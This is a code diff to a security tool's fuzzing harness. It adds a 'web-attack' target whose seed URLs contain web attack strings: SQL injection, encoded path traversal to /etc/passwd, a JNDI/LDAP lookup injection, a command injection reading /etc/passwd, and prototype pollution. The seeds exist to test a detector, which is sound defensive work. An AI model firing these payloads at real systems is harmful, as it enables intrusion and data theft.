@@ -26,7 +26,7 @@ if str(ROOT) not in sys.path:
 from megalodon import apk_review, crypto_inventory, domain_signals, epss, firmware_keys, incident_atlas  # noqa: E402
 from megalodon import journal_integrity, login_watch, measured_boot, public_suffix, validation  # noqa: E402
 from megalodon import cve_records, trust_store, warninglists, web_crash_review, web_exposure  # noqa: E402
-from megalodon import block_codecs, rsa_weakness, web_review  # noqa: E402
+from megalodon import block_codecs, rsa_weakness, web_attack, web_review  # noqa: E402
 from megalodon import dex_strings, misp_feed, misp_share_guard, squashfs_reader, threat_feeds, ubuntu_notices  # noqa: E402
 
 from parser_fuzz import Target  # noqa: E402
@@ -495,6 +495,18 @@ def _access(data):
     reviewer.report('fuzz')
 
 
+def _attack_seeds():
+    return [b'/p?id=1%27%20OR%20%271%27=%271&next=https%3A%2F%2Fa.example%2F%3Fq%3D1%2F**%2Funion%2F**%2Fselect%201,2',
+            b'/%c0%ae%c0%ae/%252e%252e%255cetc/passwd?file=..%u2215..%5cx%00.png&%5f_proto__[a]=1',
+            b'/search?q=\\x22 or \\"1\\"=\\n1&u=%24%7Bjndi:ldap://a/b%7D&c=;cat%20/etc/passwd&/*!50000x*/']
+
+
+def _attack(data):
+    shown = web_attack.inspect(data.decode('utf-8', 'replace'))
+    if not shown.kinds <= set(web_attack.KINDS) or len(shown.parameters) > 5:
+        raise AssertionError('a kind or a parameter out of bounds')
+
+
 def _trust_seeds():
     return [b'-----BEGIN CERTIFICATE-----\n' + base64.encodebytes(_certificate_seeds()[0]) +
             b'-----END CERTIFICATE-----\n', b'[http]\n\tsslVerify = false\nca_certificate = /tmp/x\n',
@@ -571,6 +583,7 @@ TARGETS = {t.name: t for t in (
     Target('ransomware-live', incident_atlas.parse_ransomware, (ValueError,), _ransomware_seeds,
            'A downloaded recent-victims list.'),
     Target('eurepoc-csv', incident_atlas.parse_eurepoc, (ValueError,), _eurepoc_seeds, 'A downloaded incident CSV.'),
+    Target('web-attack', _attack, (), _attack_seeds, 'What `megalodon web-review` looks for in an address.'),
     Target('web-crash-log', _crashes, (), _crash_seeds, 'What `megalodon web-crashes` reads.'),
     Target('zeek-conn-case', _zeek, (public_pcap_case.PublicCaseError,), _zeek_seeds,
            'A public dataset\'s Zeek conn.log that tools/public_zeek_case.py cuts into labelled cases.'),
